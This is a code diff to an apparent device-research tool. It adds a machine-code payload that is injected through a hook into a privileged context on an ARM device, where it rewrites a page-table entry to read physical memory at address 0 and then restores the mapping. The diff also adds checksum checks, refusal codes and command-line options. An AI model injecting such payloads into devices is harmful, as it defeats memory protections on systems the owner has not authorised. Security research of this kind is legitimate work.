@@ -387,6 +387,61 @@ def use_m2_image() -> None:
     MR_MAX_ENTRIES = 0
     MR_POOL_WORDS = 10
 
+
+# --- T-289 mode-4 C' one-shot PA-0 read (SELECTABLE, NOT the default) ---------
+# One 424-byte A32 payload at the T-255 layout-B placement - exactly the T-261
+# footprint (106 words, 27 x 16-B install blocks, 8 B margin).  Mode 4 takes NO
+# host address: the request is (mode=4, arg0=0, arg1=0x160) and the image masks
+# IRQ+FIQ, re-checks the measured MMU state (TTBR0 0x3F00404A whole-word, TTBCR
+# 0x21, DACR 1) and the dormant PA-0 L2 (16 x 0x00005615, F101), records L1[0]
+# at +0x34 and refuses unless it is 0, maps L1[0] = 0x3F006001 (the reset
+# builder's own word) with STR -> DCCMVAU(PoU) -> DSB -> TLBIMVA(0) -> DSB -> ISB,
+# copies [0, 0x160) of PA 0 into the data area with a checksum, restores L1[0]=0
+# with the same maintenance and verifies the read-back at +0x3C, restores the
+# CPSR and tail-calls.  The counter guard sits BEFORE cpsid: the deterministic
+# n=2 second invocation is a no-op that touches no CP15 register and no table
+# word.  Refusal codes 0xE0/0xE2/0xE3/0xE4/0xE5, all before any table write.
+# Design + offline verification: research/disassembly/T-289-cprime-design.md;
+# scripts/disassembly/t289_cprime_image.py re-assembles this exact word list
+# with clang (byte-for-byte) and proves the semantics with an interpreter.
+M4READ = False
+MR4_ARG0 = 0                      # the fixed source: VA 0 (no host address)
+MR4_ARG1 = 0x160                  # the fixed first-round read: the vectors
+MR4_COUNT = 88                    # MR4_ARG1 // 4 words per round
+MR4_IMAGE_WORDS = [
+    0xE59FC184, 0xE58C0018, 0xE58C101C, 0xE59C3020, 0xE2833001, 0xE58C3020,
+    0xE59F2170, 0xE1530002, 0x1A000054, 0xE10F2000, 0xE58C2038, 0xF10C00C0,
+    0xE59C0004, 0xE59C1008, 0xE59C200C, 0xE3500004, 0x13A020E0, 0x1A000048,
+    0xE3510000, 0x13A020E0, 0x1A000045, 0xE3520E16, 0x13A020E0, 0x1A000042,
+    0xEE122F10, 0xE59F3128, 0xE1520003, 0x13A020E2, 0x1A00003D, 0xEE122F50,
+    0xE3520021, 0x13A020E2, 0x1A000039, 0xEE132F10, 0xE3520001, 0x13A020E2,
+    0x1A000035, 0xE59F1108, 0xE3052615, 0xE3A00010, 0xE4913004, 0xE1530002,
+    0x13A020E4, 0x1A00002E, 0xE2500001, 0x1AFFFFF9, 0xE59F30D8, 0xE5932000,
+    0xE58C2034, 0xE3520000, 0x13A020E3, 0x1A000026, 0xE59F20C4, 0xE5832000,
+    0xEE073F3B, 0xF57FF04F, 0xE3A00000, 0xEE080F37, 0xF57FF04F, 0xF57FF06F,
+    0xE28C0040, 0xE3A01000, 0xE3A0C000, 0xE3510E16, 0x2A000003, 0xE4912004,
+    0xE4802004, 0xE08CC002, 0xEAFFFFF9, 0xE1A0200C, 0xE59FC06C, 0xE58C202C,
+    0xE3A00058, 0xE58C0028, 0xE59F2070, 0xE58C2030, 0xE3A02001, 0xE58C2024,
+    0xE3A02000, 0xE5832000, 0xEE073F3B, 0xF57FF04F, 0xE3A00000, 0xEE080F37,
+    0xF57FF04F, 0xF57FF06F, 0xE5932000, 0xE58C203C, 0xE3520000, 0x13A020E5,
+    0x0A000000, 0xE58C2024, 0xE59C2038, 0xE121F002, 0xE59C0018, 0xE59C101C,
+    0xE59FF000, 0xE320F000, 0x4005B90C, 0x40E4EB00, 0x5A5A0001, 0x3F00404A,
+    0x3F004000, 0x3F006001, 0x52454144, 0x3F006000,]
+MR4_IMAGE_LEN = 424
+MR4_IMAGE_SHA256 = "2f583e99103733c1209724c1e63aad33eebd15e171f63e6aef7d003c0c3e3337"
+
+
+def use_m4_image() -> None:
+    """T-289: install the mode-4 C' one-shot PA-0 read image."""
+    global M4READ, MR_IMAGE_WORDS, MR_IMAGE_LEN, MR_IMAGE_SHA256, MR_MAX_ENTRIES
+    global MR_POOL_WORDS
+    M4READ = True
+    MR_IMAGE_WORDS = list(MR4_IMAGE_WORDS)
+    MR_IMAGE_LEN = MR4_IMAGE_LEN
+    MR_IMAGE_SHA256 = MR4_IMAGE_SHA256
+    MR_MAX_ENTRIES = 0
+    MR_POOL_WORDS = 7
+
 # --- T-268 mode-3 sparse L1 dump (SELECTABLE, NOT the default) ---------------
 # One 416-byte A32 payload at the T-255 layout-B placement.  It scans all 2048
 # first-level descriptors of the measured TTBR0 table (VA 0x3F004000..0x3F006000,
@@ -820,8 +875,24 @@ def memread_sweep(state, blocks, n, mode: int, arg0: int, arg1: int) -> dict:
     add("RES_SUM = the checksum over the captured data",
         len(data) == count and (sum(data) & 0xFFFFFFFF) == total,
         f"sum {total:#010x}")
-    add("RES_ARG0/RES_ARG1 echo the request", (echo0, echo1) == (arg0 & 0xFFFFFFFF, arg1 & 0xFFFFFFFF),
-        f"echo {echo0:#010x}/{echo1:#010x}")
+    if M4READ and mode == 4:
+        # T-289: +0x34/+0x38/+0x3C are RES_OBS_L1 / RES_CPSR / RES_L1_POST
+        obs_l1 = flat[MR_RES_ARG0_OFF // 4]
+        cpsr = flat[MR_RES_ARG1_OFF // 4]
+        l1_post = flat[15]
+        add("RES_OBS_L1 == 0 (no live low mapping before the write)", obs_l1 == 0,
+            f"{obs_l1:#010x}")
+        add("RES_L1_POST == 0 (the unmap verified by read-back)", l1_post == 0,
+            f"{l1_post:#010x}")
+        add("RES_CPSR mode field is PL1 System (the hook context)",
+            (cpsr & 0x1F) == 0x1F, f"{cpsr:#010x}")
+        add("RES_CPSR is the measured hook context 0x6000001F", cpsr == 0x6000001F,
+            f"{cpsr:#010x}", hard=False)
+        add("RES_COUNT = 88 (the fixed vectors read)", count == MR4_COUNT,
+            f"count {count}")
+    else:
+        add("RES_ARG0/RES_ARG1 echo the request", (echo0, echo1) == (arg0 & 0xFFFFFFFF, arg1 & 0xFFFFFFFF),
+            f"echo {echo0:#010x}/{echo1:#010x}")
     if M2READ and mode == 2:
         desc = flat[15]                     # OUT+0x3c, RES_DESC
         add("RES_DESC is a 64-KB large page at 0x3F000000 with PL1 access",
@@ -838,7 +909,9 @@ def memread_sweep(state, blocks, n, mode: int, arg0: int, arg1: int) -> dict:
             (data[0] & 0x1F) == 0x1F, f"CPSR {data[0]:#010x}")
     hard_failed = [c["name"] for c in checks if c["hard"] and not c["ok"]]
     structurally_empty = (res_state == 0 and magic != MR_RES_MAGIC and count == 0)
-    if not hard_failed:
+    if M4READ and mode == 4 and res_state in (0xE0, 0xE2, 0xE3, 0xE4, 0xE5):
+        label = "REFUSED"    # T-289: the payload refused before any table write
+    elif not hard_failed:
         label = "PASS"
     elif structurally_empty:
         label = "INCONCLUSIVE"
@@ -1081,6 +1154,20 @@ def _check_image_memread() -> int:
         need(MR2_PAGE <= MR2_SRC < MR2_PAGE + MR2_PAGE_LEN, "the mode-2 target left the page")
         need(MR2_L2_VA in range(MR2_PAGE, MR2_PAGE + MR2_PAGE_LEN),
              "the L2 read left the mode-2 page")
+    if M4READ:
+        need(len(MR_IMAGE_WORDS) * 4 == MR_IMAGE_LEN, "the mode-4 image length drifted")
+        need(MR_IMAGE_LEN == MR4_IMAGE_LEN, "the mode-4 image is not the pinned length")
+        need(MR4_ARG0 == 0, "the mode-4 request must carry no host address")
+        need(MR4_ARG1 == 0x160 and MR4_ARG1 == MR2_MAXLEN,
+             "the mode-4 length is not the fixed first-round read")
+        need(MR_DATA_OFF + 4 * MR4_COUNT <= MR_OUT_LEN,
+             "the mode-4 capture exceeds the output")
+        need(MR_POOL_WORDS == 7, "the mode-4 pool size drifted")
+        need(MR_IMAGE_WORDS[15] == 0xE3500004, "the mode-4 mode gate drifted")
+        need(MR_IMAGE_WORDS[21] == 0xE3520E16, "the mode-4 length gate drifted")
+        need(MR_IMAGE_WORDS[53] == 0xE5832000, "the mode-4 L1[0] map store drifted")
+        need(MR_IMAGE_WORDS[57] == 0xEE080F37, "the mode-4 map TLBIMVA drifted")
+        need(MR_IMAGE_WORDS[79] == 0xE5832000, "the mode-4 restore store drifted")
     if S1SREAD:
         need(len(MR_IMAGE_WORDS) * 4 == MR_IMAGE_LEN,
              "the sparse-dump image length drifted")
@@ -1119,7 +1206,7 @@ def _check_image_memread() -> int:
             tgt = va + 8 + 4 * off
             need(MR_A_VA <= tgt < MR_A_VA + MR_CODE_SPAN,
                  f"branch at {va:#x} -> {tgt:#x} outside the image")
-    if L1READ or M2READ or S1SREAD:
+    if L1READ or M2READ or S1SREAD or M4READ:
         idx = MR_IMAGE_WORDS.index(0x4005B90C) if 0x4005B90C in MR_IMAGE_WORDS else -1
         need(0 <= idx <= len(MR_IMAGE_WORDS) - 5
              and MR_IMAGE_WORDS[idx - 1] == 0xE320F000
@@ -1412,7 +1499,8 @@ def plan_readout() -> int:
 
 
 MR_MODE_NAME = {0: "CP15 + CPSR snapshot", 1: "runtime L1 entry dump",
-                2: "bounded memory copy", 3: "sparse L1 dump (all non-fault entries)"}
+                2: "bounded memory copy", 3: "sparse L1 dump (all non-fault entries)",
+                4: "C' one-shot PA-0 read"}
 
 
 def plan_memread(mode: int, arg0: int, arg1: int) -> int:
@@ -1425,10 +1513,11 @@ def plan_memread(mode: int, arg0: int, arg1: int) -> int:
     fixed by (mode, arg0, arg1); the payload validates its checksum before any
     read and does work only on its first invocation.
     """
-    if mode not in (0, 1, 2) and not (S1SREAD and mode == 3):
+    if mode not in (0, 1, 2) and not (S1SREAD and mode == 3) and not (M4READ and mode == 4):
         print(f"REFUSING: unknown memread mode {mode}")
         return 2
-    if mode not in (0, 1) and not (M2READ and mode == 2) and not (S1SREAD and mode == 3):
+    if (mode not in (0, 1) and not (M2READ and mode == 2)
+            and not (S1SREAD and mode == 3) and not (M4READ and mode == 4)):
         print(f"REFUSING: unknown memread mode {mode}")
         return 2
     if M2READ:
@@ -1442,6 +1531,15 @@ def plan_memread(mode: int, arg0: int, arg1: int) -> int:
     if L1READ:
         print(f"# T-258 mode-1 L1-read image: {len(MR1_SPANS)} spans, {MR1_ARG1} words, "
               f"table VA {MR1_ARG0:#010x}; the spans are image constants (not host words)")
+    if M4READ:
+        print("# T-289 mode-4 C' one-shot PA-0 read: NO host address; the fixed request")
+        print(f"#   is (mode=4, arg0=0, arg1={MR4_ARG1:#x}); the image masks IRQ+FIQ,")
+        print("#   re-checks TTBR0 0x3F00404A/TTBCR 0x21/DACR 1 + the 16 x 0x00005615 L2,")
+        print("#   refuses if L1[0] != 0, maps L1[0]=0x3F006001 (the reset builder's own")
+        print("#   word) with STR -> DCCMVAU -> DSB -> TLBIMVA(0) -> DSB -> ISB, copies")
+        print(f"#   [0, {MR4_ARG1:#x}) of PA 0 with a checksum, restores + verifies")
+        print("#   L1[0]=0, restores the CPSR, tail-calls; the n=2 second invocation")
+        print("#   is a NO-OP (the guard sits before cpsid).")
     pre = mr_prestate_words(mode, arg0, arg1)
     print(f"# T-252 amended memory-read round (mode {mode}: {MR_MODE_NAME[mode]}) - DRY RUN.")
     print(f"# slice REC={REC_BASE:#010x}; nothing below 0x{RECORD_HI:X}; op 0x1027 only.")
@@ -3145,6 +3243,18 @@ def plan_zeropop(mode: int, arg0: int, arg1: int) -> int:
     print("# Every 0x124A write is a 16-B RMW; dword 3 comes from the read immediately")
     print("# before the write (K0_BASE's node-0 link word; Failure F98).")
     print(f"# pooled-argument image: {MR_IMAGE_LEN} B sha256 {MR_IMAGE_SHA256}")
+    if M4READ:
+        print("# T-289 mode-4 outcomes (the C' contract):")
+        print("#   PASS: RES_STATE 1, count 88, +0x34 == 0, +0x3C == 0, the eight words")
+        print("#         at 0x00..0x1C vector-shaped (B/BLX or LDR-pc) - ROM/SRAM confirmed")
+        print("#   INCONCLUSIVE: all-zero / all-0xFFFFFFFF / a short-period repeat; or")
+        print("#         6-7/8 vector slots; or no vector table - report, do not retry")
+        print("#   REFUSED: RES_STATE in 0xE0/0xE2/0xE3/0xE4/0xE5 - no table write happened;")
+        print("#         +0x34/+0x3C carry the offending words; 0xE2 = the live CPU state")
+        print("#         is not the twice-measured one - re-derive, do not retry")
+        print("#   FAIL: no capture (hang or reboot at the read) - the battery-pull class;")
+        print("#         volatile only; power-cycle, record the phase")
+        print("#   ANOMALY: state 1 but count/sum/magic disagree - stop, no retry")
     _emit("STEP", comment="P0 OpenSession + 0x124A baseline (stability double-read)")
     _emit("CMD", OP_OPEN, [1], "OpenSession(1)")
     _emit("CMD", OP_RDWR, [ZP_HOOK_OFF], "baseline k1 hook grain [+0x124A]")
@@ -3530,6 +3640,11 @@ def main() -> int:
                     help="T-261 mode-2 bounded read: the mode-2 image at layout B; reads "
                          "--src/--len from the F88-measured 64-KB page at 0x3F000000 "
                          "(implies --memread-b)")
+    ap.add_argument("--memread-cprime", action="store_true",
+                    help="T-289 mode-4 C' one-shot PA-0 read: the fixed [0,0x160) vectors "
+                         "read through the reset builder's own L1[0]=0x3F006001 mapping, "
+                         "restored and verified within the same invocation; implies "
+                         "--memread-b; takes NO --src/--len (refused if either is set)")
     ap.add_argument("--memread-l1s", action="store_true",
                     help="T-268 mode-3 sparse L1 dump: the mode-3 image at layout B; "
                          "emits every non-fault first-level entry as (index, descriptor) "
@@ -3559,7 +3674,7 @@ def main() -> int:
     if args.getobject_probe:
         if (args.plan or args.check_image or args.merged or args.readout or args.memread
                 or args.memread_b or args.memread_l1 or args.memread_c
-                or args.memread_l1s or args.restore):
+                or args.memread_cprime or args.memread_l1s or args.restore):
             print("REFUSING: --getobject-probe is a standalone mode")
             return 2
         if args.run:
@@ -3572,6 +3687,8 @@ def main() -> int:
         args.memread_b = True
     if args.memread_c:
         args.memread_b = True
+    if args.memread_cprime:
+        args.memread_b = True
     if args.memread_l1s:
         args.memread_b = True
     if args.memread_b:
@@ -3581,6 +3698,8 @@ def main() -> int:
             use_l1_image()
         if args.memread_c:
             use_m2_image()
+        if args.memread_cprime:
+            use_m4_image()
         if args.memread_l1s:
             use_s1s_image()
 
@@ -3605,6 +3724,12 @@ def main() -> int:
                       f"4-aligned value <= {MR2_MAXLEN:#x}")
                 return 2
             mem_mode, mem_arg0, mem_arg1 = 2, args.src & 0xFFFFFFFF, args.len
+        elif args.memread_cprime:
+            if args.src != 0xB34 or args.len != 0x20:
+                print("REFUSING: --memread-cprime takes no --src/--len "
+                      "(the request is the fixed (0, 0x160))")
+                return 2
+            mem_mode, mem_arg0, mem_arg1 = 4, MR4_ARG0, MR4_ARG1
         elif args.memread_l1:
             mem_mode, mem_arg0, mem_arg1 = 1, MR1_ARG0, MR1_ARG1
         elif args.stage != 1:
